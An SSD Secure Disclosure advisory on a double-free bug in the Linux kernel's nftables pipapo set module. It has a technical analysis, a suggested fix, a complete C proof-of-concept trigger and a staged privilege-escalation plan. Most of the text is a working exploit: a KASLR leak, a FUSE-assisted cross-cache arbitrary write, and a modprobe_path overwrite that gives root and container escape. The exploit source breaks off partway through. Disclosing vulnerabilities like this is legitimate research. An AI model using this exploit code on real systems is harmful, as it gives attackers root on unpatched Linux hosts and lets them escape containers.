@@ -1,0 +1,1975 @@
+# SSD Advisory – Linux Kernel Pipapo Set Double Free LPE
+
+- [July 8, 2025](https://ssd-disclosure.com/2025/07/08/)
+- [SSD Secure Disclosure technical team](https://ssd-disclosure.com/author/ssd-secure-disclosure-technical-team/)
+- [Vulnerability publication](https://ssd-disclosure.com/category/vulnerability-publication/)
+
+##### **Summary**
+
+A critical double free vulnerability in the `pipapo set` module of the Linux kernel’s NFT subsystem has been discovered.
+
+An unprivileged attacker can exploit this vulnerability by sending a specially crafted `netlink` message, triggering double-free error with high stability. The attacker can take advantage of kernel exploitation techniques to achieve local privilege escalation.
+
+##### **Credit**
+
+Two independent security researchers working with SSD Secure Disclosure.
+
+##### **Vendor Response**
+
+Linux has been notified of the vulnerability but has not provided any update since Feb 17th 2025, while there is a patch available, [https://patchwork.ozlabs.org/project/netfilter-devel/patch/20250127234904.407398-1-pablo@netfilter.org/](https://patchwork.ozlabs.org/project/netfilter-devel/patch/20250127234904.407398-1-pablo@netfilter.org/),it is unclear if it was merged.
+
+##### **Affected Versions**
+
+- Linux Kernel version 5.6-rc1 to version 6.13-rc3
+
+With the following compile directives:
+
+```
+CONFIG_INIT_STACK_ALL_ZERO=n
+CONFIG_NETFILTER=y
+CONFIG_NF_TABLES=y
+CONFIG_USER_NS=y
+```
+
+`CAP_NET_ADMIN` – capability is also required.
+
+Here `CONFIG_INIT_STACK_ALL_ZERO` must be set to `n`, because the vulnerability is triggered by an uninitialized local variable, while the hardening option will default initialize local variables to zero.
+
+It has been observed that some distributions, such as the Red Hat Enterprise Linux (tested on `almalinux 9.5`, which claims to be binary compatible with RHEL), do not enable the `CONFIG_INIT_STACK_ALL_ZERO` option by default.
+
+##### Technical Analysis
+
+In `nft_add_set_elem` function in `net/netfilter/nf_tables_api.c`, `elem` is uninitialized in stack when `CONFIG_INIT_STACK_ALL_ZERO` config option is not set.
+
+The function uses the `NFTA_SET_ELEM_KEY` user passed in to initialize `elem` content.
+
+It only sets the memory content up to `klen`, while the remaining data is left unchanged, and will contain uninitialized data previously left on the stack.
+
+The exact content of uninitialized value in `elem.key.buf` may depend on the kernel version as well as the compiler.
+
+During experimentation, it was found that most of these values are pointers, which will contaminate the key, causing double free.
+
+When these values happen to be all zero, the error path will not be triggered.
+
+However, the attacker can achieve high stability by brute forcing all possible key lengths, and finding the key length that triggers the bug for that specific kernel.
+
+When removing the element, the`nft_pipapo_remove` function first needs to match the key to find the element reference and remove it.
+
+However, as previously identified, the key was uninitialized when inserting, so it will not find the element and remove it.
+
+The element will be freed twice, thus causing a double free vulnerability.
+
+The `elem_priv` will be freed twice. Meanwhile, the `elem_priv` size can vary from `32byte` to `256byte`, depending on an attacker-controlled input `udata`.
+
+This provided extra capability for the attacker.
+
+The vulnerability is similar to [CVE-2023-4004](https://github.com/google/security-research/blob/master/pocs/linux/kernelctf/CVE-2023-4004_lts_cos_mitigation/docs/exploit.md), but additionally requires the kernel compile option`CONFIG_INIT_STACK_ALL_ZERO` not set.
+
+##### Suggest Fix
+
+It is suggested that adding zero initialization to the variable `struct nft_set_elem elem` in `nft_add_set_elem` function in `nf_tables_api.c`.
+
+Enabling the `CONFIG_INIT_STACK_ALL_ZERO` kernel compilation option also helps mitigate the vulnerability.
+
+##### Proof of Concept
+
+4.  
+
+The following developed proof of concept code in `poc.c`. The main steps are as follows:
+
+1.  Setup table and `pipapo set`. The last field will have extra padding bytes, which is uninitialized and will trigger the vulnerability.
+2.  Delete the `setelem`. Because the remove method doesn’t find the element, it will not remove the reference. This is the first free of `elem->priv`.
+3.  Delete the whole set, to trigger the second free of `elem->priv`.
+
+```
+#define _GNU_SOURCE 1#include <stdio.h>
+#include <time.h>
+#include <string.h>
+#include <unistd.h>
+#include <stdlib.h>
+#include <fcntl.h>
+#include <net/if.h>
+#include <sys/ioctl.h>
+#include <sched.h>
+#include <linux/netfilter.h>
+#include <linux/netfilter/nf_tables.h>
+#include <libmnl/libmnl.h>
+#include <libnftnl/table.h>
+#include <libnftnl/chain.h>
+#include <libnftnl/rule.h>
+#include <libnftnl/expr.h>
+#include <libnftnl/set.h>
+
+#define COLOR_GREEN "\033[32m"
+#define COLOR_RED "\033[31m"
+#define COLOR_YELLOW "\033[33m"
+#define COLOR_BLUE "\033[34m"
+#define COLOR_DEFAULT "\033[0m"
+#define COLOR_BOLD "\033[1m"
+#define COLOR_BRIGHT_BLUE "\033[94m"
+
+#define logd(fmt, ...) dprintf(2, "[*] %s:%d "
+  fmt "\n", __FILE__, __LINE__, # #__VA_ARGS__)
+#define logi(fmt, ...) dprintf(2, COLOR_BLUE COLOR_BOLD "[+] %s:%d "
+  fmt "\n"
+  COLOR_DEFAULT, __FILE__, __LINE__, # #__VA_ARGS__)
+#define logw(fmt, ...) dprintf(2, COLOR_YELLOW COLOR_BOLD "[!] %s:%d "
+  fmt "\n"
+  COLOR_DEFAULT, __FILE__, __LINE__, # #__VA_ARGS__)
+#define logs(fmt, ...) dprintf(2, COLOR_GREEN COLOR_BOLD "[+] %s:%d "
+  fmt "\n"
+  COLOR_DEFAULT, __FILE__, __LINE__, # #__VA_ARGS__)
+#define loge(fmt, ...) dprintf(2, COLOR_RED COLOR_BOLD "[-] %s:%d "
+  fmt "\n"
+  COLOR_DEFAULT, __FILE__, __LINE__, # #__VA_ARGS__)
+#define die(fmt, ...)\
+do\ {
+  \
+  loge(fmt, # #__VA_ARGS__);\
+  loge("Exit at line %d", __LINE__);\
+  exit(1);\
+} while (0)
+
+static int tbl_cnt = 0;
+
+static struct nftnl_set_elem * add_set_elem(struct nftnl_set * s, char * buf, size_t buflen) {
+  struct nftnl_set_elem * ele;
+  ele = nftnl_set_elem_alloc();
+  nftnl_set_elem_set(ele, NFTNL_SET_ELEM_KEY, buf, buflen);
+  nftnl_set_elem_add(s, ele);
+  return ele;
+}
+
+static struct nftnl_set * add_set(int klen) {
+  struct nftnl_set * a = NULL;
+  char buf[4096];
+  uint8_t field_lengths[16];
+
+  a = nftnl_set_alloc();
+  if (a == NULL) {
+    perror("OOM");
+  }
+
+  char tbl_name[200];
+  memset(tbl_name, 0, sizeof(tbl_name));
+  snprintf(tbl_name, sizeof(tbl_name), "table%d", tbl_cnt);
+  // printf("%s", tbl_name);
+
+  nftnl_set_set_str(a, NFTNL_SET_TABLE, tbl_name);
+  nftnl_set_set_str(a, NFTNL_SET_NAME, "set");
+  nftnl_set_set_u32(a, NFTNL_SET_FLAGS, NFT_SET_INTERVAL | NFT_SET_CONCAT);
+  nftnl_set_set_u32(a, NFTNL_SET_FAMILY, NFPROTO_IPV4);
+  nftnl_set_set_u32(a, NFTNL_SET_KEY_LEN, klen);
+  nftnl_set_set_u32(a, NFTNL_SET_KEY_TYPE, 13);
+  nftnl_set_set_u32(a, NFTNL_SET_ID, 1);
+  memset(field_lengths, 0x4, sizeof(field_lengths));
+
+  int idx = klen / 4 - 2;
+  int cnt = klen / 4;
+  field_lengths[idx] = 5;
+  // field_lengths[1] = 4;
+  // if (!nftnl_set_set_data(a, NFTNL_SET_DESC_CONCAT, field_lengths, 17))
+  // 	print_err("oversized NFTNL_SET_DESC_CONCAT data accepted");
+  if (nftnl_set_set_data(a, NFTNL_SET_DESC_CONCAT, field_lengths, cnt))
+    perror("setting NFTNL_SET_DESC_CONCAT failed");
+
+  return a;
+}
+
+void second_free(int klen) {
+  struct mnl_socket * nl;
+  char buf[MNL_SOCKET_BUFFER_SIZE];
+  struct nlmsghdr * nlh;
+  struct mnl_nlmsg_batch * batch;
+  int seq;
+  nl = mnl_socket_open(NETLINK_NETFILTER);
+  if (nl == NULL)
+    die("mnl_socket_open");
+
+  if (mnl_socket_bind(nl, 0, MNL_SOCKET_AUTOPID) < 0)
+    die("mnl_socket_bind");
+
+  seq = time(NULL);
+
+  struct nftnl_set * set = add_set(klen);
+
+  batch = mnl_nlmsg_batch_start(buf, sizeof(buf));
+
+  nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+  mnl_nlmsg_batch_next(batch);
+
+  nlh = nftnl_set_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+    NFT_MSG_DELSET, NFPROTO_IPV4,
+    NLM_F_ACK, seq++);
+  nftnl_set_elems_nlmsg_build_payload(nlh, set);
+  mnl_nlmsg_batch_next(batch);
+
+  nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+  mnl_nlmsg_batch_next(batch);
+
+  if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+      mnl_nlmsg_batch_size(batch)) < 0)
+    die("mnl_socket_sendto");
+
+  mnl_nlmsg_batch_stop(batch);
+
+  int ret = mnl_socket_recvfrom(nl, buf, sizeof(buf));
+  if (ret == -1)
+    die("mnl_socket_recvfrom");
+
+  ret = mnl_cb_run(buf, ret, 0, mnl_socket_get_portid(nl), NULL, NULL);
+  // if (ret < 0)
+  //     die("mnl_cb_run");
+
+  mnl_socket_close(nl);
+}
+
+void first_free(int klen) {
+  char buf[MNL_SOCKET_BUFFER_SIZE];
+  struct nlmsghdr * nlh;
+  struct mnl_socket * nl;
+  struct mnl_nlmsg_batch * batch;
+  int seq;
+
+  nl = mnl_socket_open(NETLINK_NETFILTER);
+  if (nl == NULL) {
+    perror("mnl_socket_open");
+    exit(EXIT_FAILURE);
+  }
+
+  if (mnl_socket_bind(nl, 0, MNL_SOCKET_AUTOPID) < 0) {
+    perror("mnl_socket_bind");
+    exit(EXIT_FAILURE);
+  }
+
+  seq = time(NULL);
+
+  struct nftnl_table * table = nftnl_table_alloc();
+  char tbl_name[200];
+  memset(tbl_name, 0, sizeof(tbl_name));
+  tbl_cnt++;
+  snprintf(tbl_name, sizeof(tbl_name), "table%d", tbl_cnt);
+  nftnl_table_set_str(table, NFTNL_TABLE_NAME, tbl_name);
+  nftnl_table_set_u32(table, NFTNL_TABLE_FAMILY, NFPROTO_IPV4);
+
+  // int klen  = 18;
+  struct nftnl_set * set = add_set(klen);
+  char buf3[200];
+  memset(buf3, 0x31, sizeof(buf3));
+  add_set_elem(set, buf3, klen);
+
+  struct nftnl_set * set2 = add_set(klen);
+
+  batch = mnl_nlmsg_batch_start(buf, sizeof(buf));
+
+  nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+  mnl_nlmsg_batch_next(batch);
+
+  nlh = nftnl_table_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+    NFT_MSG_NEWTABLE, NFPROTO_IPV4,
+    NLM_F_APPEND | NLM_F_CREATE | NLM_F_ACK,
+    seq++);
+  nftnl_table_nlmsg_build_payload(nlh, table);
+  // nftnl_table_free(table);
+  mnl_nlmsg_batch_next(batch);
+
+  nlh = nftnl_set_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+    NFT_MSG_NEWSET, NFPROTO_IPV4,
+    NLM_F_APPEND | NLM_F_CREATE | NLM_F_ACK, seq++);
+  nftnl_set_nlmsg_build_payload(nlh, set);
+  // nftnl_set_free(set);
+  mnl_nlmsg_batch_next(batch);
+
+  nlh = nftnl_set_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+    NFT_MSG_NEWSETELEM, NFPROTO_IPV4,
+    NLM_F_APPEND | NLM_F_CREATE | NLM_F_ACK, seq++);
+  nftnl_set_elems_nlmsg_build_payload(nlh, set);
+  // nftnl_set_free(set);
+  mnl_nlmsg_batch_next(batch);
+
+  nlh = nftnl_set_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+    NFT_MSG_DELSETELEM, NFPROTO_IPV4,
+    NLM_F_ACK, seq++);
+  nftnl_set_elems_nlmsg_build_payload(nlh, set2);
+  // nftnl_set_elem_nlmsg_build_payload(nlh, ele);
+  // nftnl_set_elem_free(ele);
+  mnl_nlmsg_batch_next(batch);
+
+  nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+  mnl_nlmsg_batch_next(batch);
+
+  if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+      mnl_nlmsg_batch_size(batch)) < 0) {
+    perror("mnl_socket_sendto");
+    exit(EXIT_FAILURE);
+  }
+
+  mnl_nlmsg_batch_stop(batch);
+
+  int ret = mnl_socket_recvfrom(nl, buf, sizeof(buf));
+  if (ret == -1) {
+    perror("mnl_socket_recvfrom");
+    exit(EXIT_FAILURE);
+  }
+
+  ret = mnl_cb_run(buf, ret, 0, mnl_socket_get_portid(nl), NULL, NULL);
+  if (ret < 0) {
+    perror("mnl_cb_run");
+    exit(EXIT_FAILURE);
+  }
+
+  mnl_socket_close(nl);
+}
+
+void write_file(const char * filename,
+  const char * buf, size_t buflen,
+    unsigned int flags) {
+  int fd;
+
+  fd = open(filename, O_WRONLY | O_CREAT | flags, 0755);
+  if (fd < 0) {
+    perror("open");
+    exit(EXIT_FAILURE);
+  }
+
+  if (write(fd, buf, buflen) != buflen) {
+    perror("write");
+    exit(EXIT_FAILURE);
+  }
+
+  close(fd);
+}
+
+void bring_interface_up(const char * ifname) {
+  int sockfd;
+  struct ifreq ifr;
+
+  sockfd = socket(AF_INET, SOCK_DGRAM, 0);
+  if (sockfd < 0) {
+    perror("socket");
+    exit(EXIT_FAILURE);
+  }
+
+  memset( & ifr, 0, sizeof(ifr));
+  strncpy(ifr.ifr_name, ifname, IFNAMSIZ);
+  ifr.ifr_flags |= IFF_UP;
+  ioctl(sockfd, SIOCSIFFLAGS, & ifr);
+
+  close(sockfd);
+}
+
+void configure_uid_map(uid_t old_uid, gid_t old_gid) {
+  char uid_map[128];
+  char gid_map[128];
+
+  sprintf(uid_map, "0 %d 1\n", old_uid);
+  sprintf(gid_map, "0 %d 1\n", old_gid);
+
+  write_file("/proc/self/uid_map", uid_map, strlen(uid_map), 0);
+  write_file("/proc/self/setgroups", "deny", strlen("deny"), 0);
+  write_file("/proc/self/gid_map", gid_map, strlen(gid_map), 0);
+}
+
+void do_unshare() {
+  if (unshare(CLONE_NEWUSER) < 0) {
+    perror("unshare");
+    exit(EXIT_FAILURE);
+  }
+
+  if (unshare(CLONE_NEWNET) < 0) {
+    perror("unshare");
+    exit(EXIT_FAILURE);
+  }
+}
+
+void setup_env() {
+  uid_t uid = getuid();
+  gid_t gid = getgid();
+
+  do_unshare();
+  configure_uid_map(uid, gid);
+  bring_interface_up("lo");
+  // setup_nftable(10);
+  for (int j = 0; j < 10000; j++) {
+    for (int i = 0; i < 4; i++) {
+      first_free(10 + i * 8);
+      second_free(10 + i * 8);
+    }
+  }
+}
+
+int main(int argc, char * argv[]) {
+  setup_env();
+
+  return 0;
+}
+
+// gcc poc.c -o poc -lnftnl -lmnl -w
+```
+
+##### LPE Exploitation
+
+Now that this vulnerability provides a strong double-free primitive, it’s easy to develop an exp. One feasible approach is as follows:
+
+###### stage 1: Leak address to bypass KASLR
+
+- Set the victim setelem’s size to 32 bytes, which will be in `kmalloc-cg-32` cache, and trigger first free, but the setelem won’t be removed in `pipapo` set.
+- Spray many chains with 32 bytes size `NFTA_CHAIN_USERDATA` to get the heap of the victim setelem back.
+- Trigger second free.
+- Spray many `seq_operations` by opening `"/proc/self/stat"`, and one of them will get the heap of the victim setelem back.
+- Dump all the chains we sprayed, and the `NFTA_CHAIN_USERDATA` of one of them will be the content of `seq_operations`, thus leaking the kernel symbol address, which allows us to bypass KASLR.
+
+###### stage 2: Build arbitrary write primitive
+
+- Spray 0x200 chains with 256 bytes size `NFTA_CHAIN_USERDATA`, which will be in `kmalloc-cg-256` cache.
+- Free one chain at regular intervals to create several holes.
+- Trigger first free of 256 bytes setelem, which will be located in one of the holes.
+- Spray 0x100 chains with the same size again to fill all the holes.
+- Trigger second free.
+- Spray many `msg_msg` with 256 bytes size `msg_msgseg`, and one of them will overlap with one of the chains’ udata. Stuck the writing of `msg_msgseg`‘s content by FUSE.
+- Free all the chains for cross-cache attack.
+- Spray many `pg_vec` to get the page of victim `msg_msgseg` back, and one of the `pg_vec`s will overlap with victim `msg_msgseg`.
+- Release the write of `msg_msgseg`, by which we modify the `pg_vec`‘s content to any address, and execute USMA attack to achieve arbitrary write.
+
+###### stage 3: Execute privilege escalation and container escape
+
+- Modify the `modprobe_path` to evil binary path by arbitrary write primitive.
+- Get root and escape the container.
+
+```
+#define _GNU_SOURCE 1
+#define _FILE_OFFSET_BITS 64
+#define FUSE_USE_VERSION 34#include <sys/xattr.h>
+#include <fuse.h>
+#include <sys/mman.h>
+#include <stdio.h>
+#include <time.h>
+#include <string.h>
+#include <unistd.h>
+#include <stdlib.h>
+#include <fcntl.h>
+#include <net/if.h>
+#include <sys/ioctl.h>
+#include <sched.h>
+#include <sys/ipc.h>
+#include <sys/msg.h>
+#include <sys/syscall.h>
+#include <linux/keyctl.h>
+#include <sys/timerfd.h>
+#include <arpa/inet.h>
+#include <net/ethernet.h>
+#include <errno.h>
+#include <pthread.h>
+#include <linux/netfilter.h>
+#include <linux/netfilter/nf_tables.h>
+#include <libmnl/libmnl.h>
+#include <libnftnl/table.h>
+#include <libnftnl/chain.h>
+#include <libnftnl/rule.h>
+#include <libnftnl/expr.h>
+#include <libnftnl/set.h>
+
+#ifndef PAGE_SIZE
+#define PAGE_SIZE 4096
+#endif
+
+#define COLOR_GREEN "\033[32m"
+#define COLOR_RED "\033[31m"
+#define COLOR_YELLOW "\033[33m"
+#define COLOR_BLUE "\033[34m"
+#define COLOR_DEFAULT "\033[0m"
+#define COLOR_BOLD "\033[1m"
+#define COLOR_BRIGHT_BLUE "\033[94m"
+
+#define logd(fmt, ...) dprintf(2, "[*] %s:%d "
+  fmt "\n", __FILE__, __LINE__, # #__VA_ARGS__)
+#define logi(fmt, ...) dprintf(2, COLOR_BLUE COLOR_BOLD "[+] %s:%d "
+  fmt "\n"
+  COLOR_DEFAULT, __FILE__, __LINE__, # #__VA_ARGS__)
+#define logw(fmt, ...) dprintf(2, COLOR_YELLOW COLOR_BOLD "[!] %s:%d "
+  fmt "\n"
+  COLOR_DEFAULT, __FILE__, __LINE__, # #__VA_ARGS__)
+#define logs(fmt, ...) dprintf(2, COLOR_GREEN COLOR_BOLD "[+] %s:%d "
+  fmt "\n"
+  COLOR_DEFAULT, __FILE__, __LINE__, # #__VA_ARGS__)
+#define loge(fmt, ...) dprintf(2, COLOR_RED COLOR_BOLD "[-] %s:%d "
+  fmt "\n"
+  COLOR_DEFAULT, __FILE__, __LINE__, # #__VA_ARGS__)
+#define die(fmt, ...)\
+do {
+  \
+  loge(fmt, # #__VA_ARGS__);\
+  loge("Exit at line %d", __LINE__);\
+  exit(1);\
+} while (0)
+
+void bind_core(int core) {
+  cpu_set_t cpu_set;
+
+  CPU_ZERO( & cpu_set);
+  CPU_SET(core, & cpu_set);
+
+  if (sched_setaffinity(0, sizeof(cpu_set_t), & cpu_set) == -1)
+    die("sched_setaffinity");
+
+  logd("Process binded to core %d", core);
+}
+
+void qword_dump(uint64_t * buf, uint64_t len) {
+  for (int i = 0; i < (len / 8); i++) {
+    printf("0x%016llx ", buf[i]);
+    if (i % 4 == 3) printf("\n");
+  }
+  printf("\n");
+}
+
+void write_file(const char * filename,
+  const char * buf, size_t buflen,
+    unsigned int flags) {
+  int fd;
+
+  fd = open(filename, O_WRONLY | O_CREAT | flags, 0755);
+  if (fd < 0)
+    die("open");
+
+  if (write(fd, buf, buflen) != buflen)
+    die("write");
+
+  close(fd);
+}
+
+void bring_interface_up(const char * ifname) {
+  int sockfd;
+  struct ifreq ifr;
+
+  sockfd = socket(AF_INET, SOCK_DGRAM, 0);
+  if (sockfd < 0)
+    die("socket");
+
+  memset( & ifr, 0, sizeof(ifr));
+  strncpy(ifr.ifr_name, ifname, IFNAMSIZ);
+  ifr.ifr_flags |= IFF_UP;
+  ioctl(sockfd, SIOCSIFFLAGS, & ifr);
+
+  close(sockfd);
+}
+
+void configure_uid_map(uid_t old_uid, gid_t old_gid) {
+  char uid_map[128];
+  char gid_map[128];
+
+  sprintf(uid_map, "0 %d 1\n", old_uid);
+  sprintf(gid_map, "0 %d 1\n", old_gid);
+
+  write_file("/proc/self/uid_map", uid_map, strlen(uid_map), 0);
+  write_file("/proc/self/setgroups", "deny", strlen("deny"), 0);
+  write_file("/proc/self/gid_map", gid_map, strlen(gid_map), 0);
+}
+
+void do_unshare() {
+  if (unshare(CLONE_NEWUSER | CLONE_NEWNS) < 0)
+    die("unshare");
+
+  if (unshare(CLONE_NEWNET) < 0)
+    die("unshare");
+}
+
+uint64_t kernel_offset = 0;
+uint64_t single_start = 0xffffffff815899d0;
+uint64_t modprobe_path = 0xffffffff837e8c60;
+
+bool leak = 0;
+
+/*-----------------------------------------------fuse utils starts-------------------------------------------------------------*/
+
+char * fuse_arg[] = {
+  "exploit",
+  "/tmp/foo",
+  NULL
+};
+int fuse_fd;
+
+int fuse_command_pipe[2];
+int fuse_reply_pipe[2];
+int fuse_victim_command_pipe[2];
+int fuse_victim_reply_pipe[2];
+#define MNT_PATH "/tmp/foo"
+
+int get_attr(const char * path, struct stat * stbuf) {
+  if (!strcmp(path, "/")) {
+    stbuf -> st_mode = S_IFDIR | 0755;
+    stbuf -> st_nlink = 2;
+    return 0;
+  } else {
+    stbuf -> st_mode = S_IFREG | 0644;
+    stbuf -> st_nlink = 1;
+    stbuf -> st_size = 0x1000;
+    return 0;
+  }
+  return -ENOENT;
+}
+
+int read_dir(const char * path, void * buf, fuse_fill_dir_t filler, off_t offset,
+  struct fuse_file_info * fi) {
+
+  filler(buf, ".", NULL, 0);
+  filler(buf, "..", NULL, 0);
+  if (!strcmp(path, "/"))
+    filler(buf, "slavin", NULL, 0);
+  return 0;
+}
+
+int evil_read(const char * path, char * buf, size_t size, off_t offset,
+  struct fuse_file_info * fi) {
+  char signal;
+  char tmp_buf[0x1000];
+
+  int err = read(fuse_command_pipe[0], & signal, 1);
+  if (err < 0)
+    die("read");
+
+  for (int i = 0; i < 0x1000; i += 8)
+    *
+    (uint64_t * )(tmp_buf + i) = (kernel_offset + modprobe_path) & (~0xfff);
+
+  if (size > 0x1000)
+    size = 0x1000;
+  if (size + offset > 0x1000)
+    size = 0x1000 - offset;
+
+  memcpy(buf, tmp_buf + offset, size);
+
+  write(fuse_reply_pipe[1], & signal, 1);
+
+  return size;
+}
+
+struct fuse_operations fuse_ops = {
+  .getattr = get_attr,
+  .readdir = read_dir,
+  .read = evil_read,
+};
+
+/*-----------------------------------------------fuse utils ends-------------------------------------------------------------*/
+
+static struct nftnl_set * add_set() {
+  struct nftnl_set * a = NULL;
+  char buf[4096];
+  uint8_t field_lengths[16];
+
+  a = nftnl_set_alloc();
+  if (a == NULL)
+    die("OOM");
+
+  nftnl_set_set_str(a, NFTNL_SET_TABLE, "table");
+  nftnl_set_set_str(a, NFTNL_SET_NAME, "set");
+  nftnl_set_set_u32(a, NFTNL_SET_FLAGS, NFT_SET_INTERVAL | NFT_SET_CONCAT);
+  nftnl_set_set_u32(a, NFTNL_SET_FAMILY, NFPROTO_IPV4);
+  nftnl_set_set_u32(a, NFTNL_SET_KEY_LEN, 18);
+  nftnl_set_set_u32(a, NFTNL_SET_KEY_TYPE, 13);
+  nftnl_set_set_u32(a, NFTNL_SET_ID, 1);
+
+  memset(field_lengths, 0x4, sizeof(field_lengths));
+
+  field_lengths[0] = 13;
+  field_lengths[1] = 4;
+
+  if (nftnl_set_set_data(a, NFTNL_SET_DESC_CONCAT, field_lengths, 2))
+    die("setting NFTNL_SET_DESC_CONCAT failed");
+  return a;
+}
+
+static struct nftnl_set_elem * add_set_elem(struct nftnl_set * s, char * buf, size_t buflen) {
+  struct nftnl_set_elem * ele;
+  ele = nftnl_set_elem_alloc();
+
+  if (leak) { // stage 2: kmalloc-cg-256 double-free
+    char _buf_udata[214] = {
+      0
+    };
+    memset(_buf_udata, 0x41, sizeof(_buf_udata));
+    nftnl_set_elem_set(ele, NFTNL_SET_ELEM_USERDATA, _buf_udata, sizeof(_buf_udata));
+  }
+
+  nftnl_set_elem_set(ele, NFTNL_SET_ELEM_KEY, buf, buflen);
+  nftnl_set_elem_add(s, ele);
+  return ele;
+}
+
+void first_free() {
+  struct mnl_socket * nl;
+  char buf[MNL_SOCKET_BUFFER_SIZE];
+  struct nlmsghdr * nlh;
+  struct mnl_nlmsg_batch * batch;
+  int seq;
+  nl = mnl_socket_open(NETLINK_NETFILTER);
+  if (nl == NULL)
+    die("mnl_socket_open");
+
+  if (mnl_socket_bind(nl, 0, MNL_SOCKET_AUTOPID) < 0)
+    die("mnl_socket_bind");
+
+  seq = time(NULL);
+
+  struct nftnl_table * table = nftnl_table_alloc();
+  nftnl_table_set_str(table, NFTNL_TABLE_NAME, "table");
+  nftnl_table_set_u32(table, NFTNL_TABLE_FAMILY, NFPROTO_IPV4);
+
+  struct nftnl_set * set = add_set();
+  struct nftnl_set * set2 = add_set();
+
+  char buf3[18] = {};
+  memset(buf3, 0x31, sizeof(buf3));
+  add_set_elem(set, buf3, sizeof(buf3));
+
+  batch = mnl_nlmsg_batch_start(buf, sizeof(buf));
+
+  nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+  mnl_nlmsg_batch_next(batch);
+
+  nlh = nftnl_table_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+    NFT_MSG_NEWTABLE, NFPROTO_IPV4,
+    NLM_F_APPEND | NLM_F_CREATE | NLM_F_ACK,
+    seq++);
+  nftnl_table_nlmsg_build_payload(nlh, table);
+  nftnl_table_free(table);
+  mnl_nlmsg_batch_next(batch);
+
+  nlh = nftnl_set_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+    NFT_MSG_NEWSET, NFPROTO_IPV4,
+    NLM_F_APPEND | NLM_F_CREATE | NLM_F_ACK, seq++);
+  nftnl_set_nlmsg_build_payload(nlh, set);
+  mnl_nlmsg_batch_next(batch);
+
+  nlh = nftnl_set_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+    NFT_MSG_NEWSETELEM, NFPROTO_IPV4,
+    NLM_F_APPEND | NLM_F_CREATE | NLM_F_ACK, seq++);
+  nftnl_set_elems_nlmsg_build_payload(nlh, set);
+  mnl_nlmsg_batch_next(batch);
+
+  nlh = nftnl_set_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+    NFT_MSG_DELSETELEM, NFPROTO_IPV4,
+    NLM_F_ACK, seq++);
+  nftnl_set_elems_nlmsg_build_payload(nlh, set2);
+  mnl_nlmsg_batch_next(batch);
+
+  nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+  mnl_nlmsg_batch_next(batch);
+
+  if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+      mnl_nlmsg_batch_size(batch)) < 0)
+    die("mnl_socket_sendto");
+
+  mnl_nlmsg_batch_stop(batch);
+
+  int ret = mnl_socket_recvfrom(nl, buf, sizeof(buf));
+  if (ret == -1)
+    die("mnl_socket_recvfrom");
+
+  ret = mnl_cb_run(buf, ret, 0, mnl_socket_get_portid(nl), NULL, NULL);
+  if (ret < 0)
+    die("mnl_cb_run");
+
+  mnl_socket_close(nl);
+
+}
+
+void second_free() {
+  struct mnl_socket * nl;
+  char buf[MNL_SOCKET_BUFFER_SIZE];
+  struct nlmsghdr * nlh;
+  struct mnl_nlmsg_batch * batch;
+  int seq;
+  nl = mnl_socket_open(NETLINK_NETFILTER);
+  if (nl == NULL)
+    die("mnl_socket_open");
+
+  if (mnl_socket_bind(nl, 0, MNL_SOCKET_AUTOPID) < 0)
+    die("mnl_socket_bind");
+
+  seq = time(NULL);
+
+  struct nftnl_set * set = add_set();
+
+  batch = mnl_nlmsg_batch_start(buf, sizeof(buf));
+
+  nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+  mnl_nlmsg_batch_next(batch);
+
+  nlh = nftnl_set_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+    NFT_MSG_DELSET, NFPROTO_IPV4,
+    NLM_F_ACK, seq++);
+  nftnl_set_elems_nlmsg_build_payload(nlh, set);
+  mnl_nlmsg_batch_next(batch);
+
+  nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+  mnl_nlmsg_batch_next(batch);
+
+  if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+      mnl_nlmsg_batch_size(batch)) < 0)
+    die("mnl_socket_sendto");
+
+  mnl_nlmsg_batch_stop(batch);
+
+  int ret = mnl_socket_recvfrom(nl, buf, sizeof(buf));
+  if (ret == -1)
+    die("mnl_socket_recvfrom");
+
+  ret = mnl_cb_run(buf, ret, 0, mnl_socket_get_portid(nl), NULL, NULL);
+  if (ret < 0)
+    die("mnl_cb_run");
+
+  mnl_socket_close(nl);
+}
+
+/*------------------------------------nft_chain utils starts---------------------------------------*/
+
+void alloc_chain(char * name) {
+  struct mnl_socket * nl;
+  char buf[MNL_SOCKET_BUFFER_SIZE];
+  struct nlmsghdr * nlh;
+  struct mnl_nlmsg_batch * batch;
+  int seq;
+  nl = mnl_socket_open(NETLINK_NETFILTER);
+  if (nl == NULL)
+    die("mnl_socket_open");
+
+  if (mnl_socket_bind(nl, 0, MNL_SOCKET_AUTOPID) < 0)
+    die("mnl_socket_bind");
+
+  seq = time(NULL);
+
+  struct nftnl_set * chain = nftnl_chain_alloc();
+
+  memset(buf, 0, sizeof(buf));
+
+  nftnl_chain_set_str(chain, NFTNL_CHAIN_TABLE, "table");
+  nftnl_chain_set_str(chain, NFTNL_CHAIN_NAME, name);
+
+  if (!leak) { // stage 1: leak
+    char data[32];
+    memset(data, 0, 24);
+    nftnl_chain_set_data(chain, NFTNL_CHAIN_USERDATA, data, sizeof(data));
+  } else { // stage 2: pwn
+    char data[255];
+    memset(data, 0, 255);
+    nftnl_chain_set_data(chain, NFTNL_CHAIN_USERDATA, data, sizeof(data));
+  }
+
